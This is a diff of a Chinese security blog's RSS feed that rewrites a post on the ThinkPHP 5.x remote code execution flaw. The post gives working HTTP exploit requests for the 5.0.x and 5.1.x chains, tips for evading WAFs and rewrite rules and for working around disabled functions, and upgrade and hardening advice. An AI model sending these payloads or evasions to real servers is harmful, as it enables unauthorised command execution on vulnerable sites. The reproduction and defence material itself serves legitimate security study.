@@ -1,20 +1,53 @@
-<?xml version="1.0" encoding="utf-8" standalone="yes"?><rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom"><channel><title>PHP on SoulJian小站</title><link>https://www.souljian.cn/tags/php/</link><description>Recent content in PHP on SoulJian小站</description><generator>Hugo -- gohugo.io</generator><language>zh-cn</language><lastBuildDate>Sun, 30 Aug 2026 10:00:00 +0800</lastBuildDate><atom:link href="https://www.souljian.cn/tags/php/index.xml" rel="self" type="application/rss+xml"/><item><title>ThinkPHP5x-RCE漏洞复现</title><link>https://www.souljian.cn/p/751088179/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088179/</guid><description>&lt;h2 id="一thinkphp-rce-利用链"&gt;一、ThinkPHP RCE 利用链
-&lt;/h2&gt;&lt;img src="https://www.souljian.cn/img/thinkphp-rce-chain.svg" alt="ThinkPHP RCE 利用链" /&gt;
-&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① 发现 ThinkPHP → ② 确认版本 → ③ __construct 注入 → ④ 执行命令 → ⑤ RCE&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="二漏洞信息"&gt;二、漏洞信息
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;5.0.x &amp;lt; 5.0.23：/index.php?s=captcha（配合 _method=__construct）
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;5.1.x &amp;lt; 5.1.31：/index.php?s=/Index/\think\app/invokefunction&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="三利用步骤"&gt;三、利用步骤
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 5.0.x 入口&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;POST /index.php?s&lt;span class="o"&gt;=&lt;/span&gt;captcha
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nv"&gt;_method&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;fetch&lt;span class="p"&gt;&amp;amp;&lt;/span&gt;&lt;span class="nv"&gt;filter&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;system&lt;span class="p"&gt;&amp;amp;&lt;/span&gt;server&lt;span class="o"&gt;[&lt;/span&gt;REQUEST_URI&lt;span class="o"&gt;]=&lt;/span&gt;whoami
+<?xml version="1.0" encoding="utf-8" standalone="yes"?><rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom"><channel><title>PHP on SoulJian小站</title><link>https://www.souljian.cn/tags/php/</link><description>Recent content in PHP on SoulJian小站</description><generator>Hugo -- gohugo.io</generator><language>zh-cn</language><lastBuildDate>Sat, 28 Nov 2026 19:40:00 +0800</lastBuildDate><atom:link href="https://www.souljian.cn/tags/php/index.xml" rel="self" type="application/rss+xml"/><item><title>ThinkPHP 5.x RCE：版本边界、两条 payload 与排查</title><link>https://www.souljian.cn/p/751088179/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088179/</guid><description>&lt;h2 id="第一屏按版本分两条路"&gt;第一屏：按版本分两条路
+&lt;/h2&gt;&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;分支&lt;/th&gt;
+&lt;th&gt;版本边界&lt;/th&gt;
+&lt;th&gt;入口&lt;/th&gt;
+&lt;th&gt;payload 特征&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;5.0.x&lt;/td&gt;
+&lt;td&gt;&amp;lt; 5.0.23&lt;/td&gt;
+&lt;td&gt;&lt;code&gt;?s=captcha&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;&lt;code&gt;_method=__construct&lt;/code&gt; 覆盖 &lt;code&gt;filter&lt;/code&gt;，再塞 &lt;code&gt;server[REQUEST_METHOD]&lt;/code&gt;&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;5.1.x&lt;/td&gt;
+&lt;td&gt;&amp;lt; 5.1.31&lt;/td&gt;
+&lt;td&gt;&lt;code&gt;?s=index/\think\Container/invokefunction&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;&lt;code&gt;function=call_user_func_array&lt;/code&gt; + &lt;code&gt;vars[0]=system&lt;/code&gt;&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;p&gt;版本边界以官方修复 commit 为准，5.0.23 / 5.1.31 之后就堵住了，别把老 payload 往新版本上套。&lt;/p&gt;
+&lt;p&gt;先确认是 ThinkPHP：访问一个不存在的控制器，报错页里出现 &lt;code&gt;ThinkPHP&lt;/code&gt; 或 &lt;code&gt;_STORAGE&lt;/code&gt; 路径就是；&lt;code&gt;/index.php?s=/&lt;/code&gt; 类路由也是特征。&lt;/p&gt;
+&lt;h2 id="最小验证"&gt;最小验证
+&lt;/h2&gt;&lt;p&gt;5.0.x：&lt;/p&gt;
+&lt;figure class="codeblock" data-lang="http"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-http" data-lang="http"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nf"&gt;POST&lt;/span&gt; &lt;span class="nn"&gt;/index.php?s=captcha&lt;/span&gt; &lt;span class="kr"&gt;HTTP&lt;/span&gt;&lt;span class="o"&gt;/&lt;/span&gt;&lt;span class="m"&gt;1.1&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="n"&gt;Content-Type&lt;/span&gt;&lt;span class="o"&gt;:&lt;/span&gt; &lt;span class="l"&gt;application/x-www-form-urlencoded&lt;/span&gt;
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 5.1.x 入口&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;GET /index.php?s&lt;span class="o"&gt;=&lt;/span&gt;/Index/&lt;span class="se"&gt;\t&lt;/span&gt;hink&lt;span class="se"&gt;\a&lt;/span&gt;pp/invokefunction&lt;span class="p"&gt;&amp;amp;&lt;/span&gt;&lt;span class="k"&gt;function&lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;call_user_func&lt;span class="p"&gt;&amp;amp;&lt;/span&gt;vars&lt;span class="o"&gt;[&lt;/span&gt;0&lt;span class="o"&gt;]=&lt;/span&gt;system&lt;span class="p"&gt;&amp;amp;&lt;/span&gt;vars&lt;span class="o"&gt;[&lt;/span&gt;1&lt;span class="o"&gt;]=&lt;/span&gt;whoami&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="四防御加固"&gt;四、防御加固
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;升级到 ThinkPHP 5.0.23+ / 5.1.31+
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;公开漏洞库里这两条链的编号并不统一，按「版本 + 入口」识别比记编号可靠
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;修改默认路由模式
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;WAF 拦截 invokefunction&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="五小结"&gt;五、小结
-&lt;/h2&gt;&lt;p&gt;ThinkPHP 5.x 的 RCE 漏洞是 ThinkPHP 最经典的漏洞。&lt;strong&gt;升级到安全版本&lt;/strong&gt;是唯一有效的防御。&lt;/p&gt;</description></item></channel></rss>
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;_method=__construct&amp;amp;filter[]=system&amp;amp;method=get&amp;amp;server[REQUEST_METHOD]=whoami&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;p&gt;5.1.x：&lt;/p&gt;
+&lt;figure class="codeblock" data-lang="http"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-http" data-lang="http"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="err"&gt;POST /index.php?s=index/\think\Container/invokefunction&amp;amp;function=call_user_func_array&amp;amp;vars[0]=system&amp;amp;vars[1][]=whoami&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;p&gt;两条都用 &lt;code&gt;whoami&lt;/code&gt; 这种只读命令验证，别写文件、别反弹 shell。返回里出现用户名字符串就是通了。&lt;/p&gt;
+&lt;h2 id="打不通怎么查"&gt;打不通怎么查
+&lt;/h2&gt;&lt;ol&gt;
+&lt;li&gt;&lt;strong&gt;&lt;code&gt;?s=&lt;/code&gt; 参数被重写规则吃掉&lt;/strong&gt;：站点用了伪静态，试 &lt;code&gt;/index.php/&lt;/code&gt; 形式或 &lt;code&gt;?s=/index/...&lt;/code&gt;。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;&lt;code&gt;captcha&lt;/code&gt; 路由不存在&lt;/strong&gt;：5.0.x 某些精简版删了验证码模块，换 &lt;code&gt;index/index&lt;/code&gt; 等已存在的路由前缀。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;回 404 带 ThinkPHP 报错页&lt;/strong&gt;：说明框架在，路由没匹配，把 &lt;code&gt;s&lt;/code&gt; 值换成本站真实控制器名。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;回 500 但没有回显&lt;/strong&gt;：&lt;code&gt;system&lt;/code&gt; 被 &lt;code&gt;disable_functions&lt;/code&gt; 禁了，换 &lt;code&gt;print_r(scandir('/'))&lt;/code&gt; 之类看是否只是禁函数。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;WAF 拦 &lt;code&gt;_method&lt;/code&gt;&lt;/strong&gt;：改成 &lt;code&gt;POST&lt;/code&gt; body 打散、或用 &lt;code&gt;get[]&lt;/code&gt; 形式绕。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;版本已经 &amp;gt; 边界&lt;/strong&gt;：转去看该版本的文件上传、模板注入、反序列化，RCE 这条别硬打。&lt;/li&gt;
+&lt;/ol&gt;
+&lt;h2 id="升级之后还剩什么"&gt;升级之后还剩什么
+&lt;/h2&gt;&lt;p&gt;ThinkPHP 5.x 到 5.1.31 之后，这条链是死的，但历史上 5.x 还有几条别的（多语言 &lt;code&gt;lang&lt;/code&gt; 参数、&lt;code&gt;request&lt;/code&gt; 覆盖等），所以&lt;strong&gt;升级到 5.1.41 / 6.x 并关掉 debug&lt;/strong&gt; 才是彻底方案：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;code&gt;app_debug&lt;/code&gt; 必须 &lt;code&gt;false&lt;/code&gt;，报错页会把路径和 SQL 全吐出来&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;app_trace&lt;/code&gt; 关掉&lt;/li&gt;
+&lt;li&gt;入口文件不要留 &lt;code&gt;index.php&lt;/code&gt; 之外的调试入口&lt;/li&gt;
+&lt;li&gt;老项目升不动的话，网关层对 &lt;code&gt;?s=&lt;/code&gt; 里带反斜杠、带 &lt;code&gt;\think\&lt;/code&gt; 的请求直接拒&lt;/li&gt;
+&lt;/ul&gt;</description></item></channel></rss>
